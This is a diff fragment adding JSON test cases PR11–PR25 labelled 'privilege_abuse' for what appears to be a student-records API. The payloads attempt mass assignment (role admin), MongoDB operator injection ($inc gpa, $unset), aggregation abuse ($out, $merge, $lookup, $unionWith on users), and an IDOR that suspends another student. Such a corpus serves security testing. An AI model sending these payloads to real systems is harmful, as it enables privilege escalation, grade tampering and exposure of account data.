+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "status": "graduated"
+   }
+  },
+  "note": "mass assignment {'status': 'graduated'}"
+ },
+ {
+  "id": "PR11",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "role": "admin"
+   }
+  },
+  "note": "mass assignment {'role': 'admin'}"
+ },
+ {
+  "id": "PR12",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "programme": "Data Science"
+   }
+  },
+  "note": "mass assignment {'programme': 'Data Science'}"
+ },
+ {
+  "id": "PR13",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "year": 4
+   }
+  },
+  "note": "mass assignment {'year': 4}"
+ },
+ {
+  "id": "PR14",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "$inc": {
+     "gpa": 1
+    }
+   }
+  },
+  "note": "$inc gpa"
+ },
+ {
+  "id": "PR15",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "$unset": {
+     "email": ""
+    }
+   }
+  },
+  "note": "$unset email"
+ },
+ {
+  "id": "PR16",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000001",
+   "updates": {
+    "$rename": {
+     "gpa": "gpa_old"
+    }
+   }
+  },
+  "note": "$rename gpa"
+ },
+ {
+  "id": "PR17",
+  "group": "privilege_abuse",
+  "endpoint": "/report",
+  "body": {
+   "stages": [
+    {
+     "$out": "students_copy"
+    }
+   ]
+  },
+  "note": "$out exfil collection"
+ },
+ {
+  "id": "PR18",
+  "group": "privilege_abuse",
+  "endpoint": "/report",
+  "body": {
+   "stages": [
+    {
+     "$merge": {
+      "into": "users"
+     }
+    }
+   ]
+  },
+  "note": "$merge into users"
+ },
+ {
+  "id": "PR19",
+  "group": "privilege_abuse",
+  "endpoint": "/report",
+  "body": {
+   "stages": [
+    {
+     "$lookup": {
+      "from": "users",
+      "pipeline": [],
+      "as": "u"
+     }
+    }
+   ]
+  },
+  "note": "$lookup users"
+ },
+ {
+  "id": "PR20",
+  "group": "privilege_abuse",
+  "endpoint": "/report",
+  "body": {
+   "stages": [
+    {
+     "$lookup": {
+      "from": "users",
+      "pipeline": [
+       {
+        "$match": {
+         "role": "admin"
+        }
+       }
+      ],
+      "as": "u"
+     }
+    }
+   ]
+  },
+  "note": "$lookup admin"
+ },
+ {
+  "id": "PR21",
+  "group": "privilege_abuse",
+  "endpoint": "/report",
+  "body": {
+   "stages": [
+    {
+     "$unionWith": "users"
+    }
+   ]
+  },
+  "note": "$unionWith users"
+ },
+ {
+  "id": "PR22",
+  "group": "privilege_abuse",
+  "endpoint": "/report",
+  "body": {
+   "stages": [
+    {
+     "$out": "students"
+    }
+   ]
+  },
+  "note": "$out overwrite students"
+ },
+ {
+  "id": "PR23",
+  "group": "privilege_abuse",
+  "endpoint": "/profile/update",
+  "body": {
+   "student_id": "S000002",
+   "updates": {
+    "$set": {
+     "status": "suspended"
+    }
+   }
+  },
+  "note": "IDOR suspend victim"
+ },
+ {
+  "id": "PR24",
+  "group": "privilege_abuse",
+  "endpoint": "/report",
+  "body": {
+   "group_by": "status"
+  },
+  "note": "student calls staff-only report"
+ },
+ {
+  "id": "PR25",
+  "group": "privilege_abuse",
+  "endpoint": "/report",
+  "body": {
+   "group_by": "programme"
+  },
+  "note": "student calls staff-only report 2"
+ }
+]
